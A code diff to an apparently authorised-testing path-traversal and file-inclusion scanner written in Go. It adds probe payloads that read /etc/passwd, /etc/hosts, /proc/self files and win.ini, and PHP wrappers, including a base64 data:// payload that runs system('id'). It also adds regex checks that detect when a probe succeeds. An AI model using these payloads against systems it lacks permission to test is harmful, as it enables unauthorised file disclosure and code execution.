@@ -29,13 +29,17 @@ func PayloadsLinux() []Payload {
 		{Value: `/etc/passwd/./`, Variant: "dot_slash", Signal: "linux_passwd", OS: "linux"},
 		{Value: `/etc/./passwd`, Variant: "dot_in_path", Signal: "linux_passwd", OS: "linux"},
 		{Value: `....\/....\/....\/etc/passwd`, Variant: "mixed_slash", Signal: "linux_passwd", OS: "linux"},
+		{Value: `..././..././..././..././etc/passwd`, Variant: "dot_slash_strip", Signal: "linux_passwd", OS: "linux"},
+		{Value: `../../../../../../../../etc/hosts`, Variant: "traversal_etc_hosts", Signal: "linux_hosts", OS: "linux"},
 		{Value: `../../../../../../../../etc/issue`, Variant: "traversal_issue", Signal: "linux_issue", OS: "linux"},
 		{Value: `../../../../../../../../etc/os-release`, Variant: "traversal_os_release", Signal: "linux_os_release", OS: "linux"},
 		{Value: `../../../../../../../../proc/self/environ`, Variant: "traversal_proc_environ", Signal: "linux_proc_environ", OS: "linux"},
 		{Value: `../../../../../../../../proc/self/cmdline`, Variant: "traversal_proc_cmdline", Signal: "linux_proc_cmdline", OS: "linux"},
+		{Value: `../../../../../../../../proc/self/status`, Variant: "traversal_proc_status", Signal: "linux_proc_status", OS: "linux"},
 		{Value: `../../../../../../../../proc/version`, Variant: "traversal_proc_version", Signal: "linux_proc_version", OS: "linux"},
 		{Value: `../../../../../../../../proc/self/maps`, Variant: "traversal_proc_maps", Signal: "linux_proc_maps", OS: "linux"},
 		{Value: `php://filter/convert.base64-encode/resource=../../../../etc/passwd`, Variant: "php_filter_base64", Signal: "linux_passwd_base64", OS: "linux"},
+		{Value: `php://filter/convert.iconv.utf-8.utf-8/resource=../../../../etc/passwd`, Variant: "php_filter_iconv", Signal: "linux_passwd", OS: "linux"},
 		{Value: `php://filter/read=string.rot13/resource=../../../../etc/passwd`, Variant: "php_filter_rot13", Signal: "linux_passwd", OS: "linux"},
 		{Value: `data://text/plain;base64,PD9waHAgc3lzdGVtKCdpZCcpOyA/Pg==`, Variant: "php_data_wrapper", Signal: "command_output", OS: "linux"},
 		{Value: `expect://id`, Variant: "php_expect_wrapper", Signal: "command_output", OS: "linux"},
@@ -64,6 +68,7 @@ func PayloadsWindows() []Payload {
 		{Value: `c:/windows/win.ini`, Variant: "win_forward_slash", Signal: "windows_ini", OS: "windows"},
 		{Value: `file:///c:/windows/win.ini`, Variant: "win_file_scheme", Signal: "windows_ini", OS: "windows"},
 		{Value: `..%5c..%5c..%5c..%5cwindows%5cwin.ini`, Variant: "win_url_encoded", Signal: "windows_ini", OS: "windows"},
+		{Value: `..%2f..%2f..%2f..%2fwindows%2fwin.ini`, Variant: "win_forward_url_encoded", Signal: "windows_ini", OS: "windows"},
 		{Value: `..%5c..%5c..%5c..%5c..%5c..%5c..%5cwindows%5csystem32%5cdrivers%5cetc%5chosts`, Variant: "win_hosts_url_encoded", Signal: "windows_hosts", OS: "windows"},
 		{Value: `..%255c..%255c..%255cwindows%255cwin.ini`, Variant: "win_double_url_encoded", Signal: "windows_ini", OS: "windows"},
 		{Value: `..%255c..%255c..%255c..%255c..%255c..%255cwindows%255csystem32%255cdrivers%255cetc%255chosts`, Variant: "win_hosts_double_url_encoded", Signal: "windows_hosts", OS: "windows"},
@@ -104,21 +109,22 @@ func MergeBalanced(linux, windows []Payload) []Payload {
 }
 
 var (
-	markupRE        = regexp.MustCompile(`(?s)<[^>]*>`)
-	passwdEntryRE   = regexp.MustCompile(`(?m)^[ \t]*root:[^:\r\n]*:0:0:[^:\r\n]*:[^:\r\n]*:[^:\r\n]*[ \t]*$`)
-	base64RunRE     = regexp.MustCompile(`[A-Za-z0-9+/]{24,}={0,2}`)
-	procMapsLineRE  = regexp.MustCompile(`(?m)^[0-9a-f]{4,}-[0-9a-f]{4,}\s+[rwxps-]{4}\s+[0-9a-f]+\s+[0-9a-f]{2}:[0-9a-f]{2}\s+\d+`)
-	procUIDGIDRE    = regexp.MustCompile(`(?i)\buid=\d+(?:\([^)]*\))?\s+gid=\d+`)
-	procEnvPathRE   = regexp.MustCompile(`(?i)(?:^|\x00)PATH=[^\x00]+`)
-	procEnvHomeRE   = regexp.MustCompile(`(?i)(?:^|\x00)HOME=[^\x00]+`)
-	procVersionRE   = regexp.MustCompile(`(?im)^linux version [0-9][^\r\n]*(?:gcc|clang) version [0-9]`)
-	osReleaseIDRE   = regexp.MustCompile(`(?m)^id=["']?[a-z0-9._-]+["']?\s*$`)
-	osReleaseNameRE = regexp.MustCompile(`(?m)^name=["'][^\r\n]+["']\s*$`)
-	osReleaseVerRE  = regexp.MustCompile(`(?m)^version_id=["'][^\r\n]+["']\s*$`)
-	linuxIssueRE    = regexp.MustCompile(`(?im)^(?:ubuntu|debian gnu/linux|alpine linux|centos linux|red hat enterprise linux)[^\r\n]*[0-9][^\r\n]*`)
-	winLoopbackRE   = regexp.MustCompile(`(?im)^\s*(?:127\.0\.0\.1|::1)\s+localhost\b`)
-	winFontRE       = regexp.MustCompile(`(?m)^\s*[^=\r\n]+\.fon\s*=`)
-	winBootEntryRE  = regexp.MustCompile(`(?im)^\s*(?:default=|multi\()`)
+	markupRE         = regexp.MustCompile(`(?s)<[^>]*>`)
+	passwdEntryRE    = regexp.MustCompile(`(?m)^[ \t]*root:[^:\r\n]*:0:0:[^:\r\n]*:[^:\r\n]*:[^:\r\n]*[ \t]*$`)
+	base64RunRE      = regexp.MustCompile(`[A-Za-z0-9+/]{24,}={0,2}`)
+	procMapsLineRE   = regexp.MustCompile(`(?m)^[0-9a-f]{4,}-[0-9a-f]{4,}\s+[rwxps-]{4}\s+[0-9a-f]+\s+[0-9a-f]{2}:[0-9a-f]{2}\s+\d+`)
+	procStatusLineRE = regexp.MustCompile(`(?m)^(?:name|state|tgid|pid|uid|gid):\s+\S+`)
+	procUIDGIDRE     = regexp.MustCompile(`(?i)\buid=\d+(?:\([^)]*\))?\s+gid=\d+`)
+	procEnvPathRE    = regexp.MustCompile(`(?i)(?:^|\x00)PATH=[^\x00]+`)
+	procEnvHomeRE    = regexp.MustCompile(`(?i)(?:^|\x00)HOME=[^\x00]+`)
+	procVersionRE    = regexp.MustCompile(`(?im)^linux version [0-9][^\r\n]*(?:gcc|clang) version [0-9]`)
+	osReleaseIDRE    = regexp.MustCompile(`(?m)^id=["']?[a-z0-9._-]+["']?\s*$`)
+	osReleaseNameRE  = regexp.MustCompile(`(?m)^name=["'][^\r\n]+["']\s*$`)
+	osReleaseVerRE   = regexp.MustCompile(`(?m)^version_id=["'][^\r\n]+["']\s*$`)
+	linuxIssueRE     = regexp.MustCompile(`(?im)^(?:ubuntu|debian gnu/linux|alpine linux|centos linux|red hat enterprise linux)[^\r\n]*[0-9][^\r\n]*`)
+	winLoopbackRE    = regexp.MustCompile(`(?im)^\s*(?:127\.0\.0\.1|::1)\s+localhost\b`)
+	winFontRE        = regexp.MustCompile(`(?m)^\s*[^=\r\n]+\.fon\s*=`)
+	winBootEntryRE   = regexp.MustCompile(`(?im)^\s*(?:default=|multi\()`)
 )
 
 // DetectSignal reports whether a traversal probe succeeded against baseline.
@@ -130,6 +136,10 @@ func DetectSignal(body, baseline, signal string) bool {
 		return hasBase64PasswdEntry(body) && !hasBase64PasswdEntry(baseline)
 	case signal == "linux_passwd":
 		return hasPasswdEntry(text) && !hasPasswdEntry(base)
+	case signal == "linux_hosts":
+		return hasLinuxHosts(text) && !hasLinuxHosts(base)
+	case signal == "linux_proc_status":
+		return hasLinuxProcStatus(text) && !hasLinuxProcStatus(base)
 	case signal == "linux_proc_version":
 		return hasLinuxProcVersion(text) && !hasLinuxProcVersion(base)
 	case signal == "linux_proc_maps":
@@ -211,6 +221,19 @@ func hasOSRelease(text string) bool {
 
 func hasLinuxIssue(text string) bool {
 	return linuxIssueRE.MatchString(text)
+}
+
+func hasLinuxHosts(text string) bool {
+	if !winLoopbackRE.MatchString(text) {
+		return false
+	}
+	return strings.Contains(text, "ip6-localhost") ||
+		strings.Contains(text, "ip6-loopback") ||
+		(strings.Contains(text, "127.0.0.1") && strings.Contains(text, "::1"))
+}
+
+func hasLinuxProcStatus(text string) bool {
+	return len(procStatusLineRE.FindAllString(text, -1)) >= 3
 }
 
 func hasWindowsHosts(text string) bool {
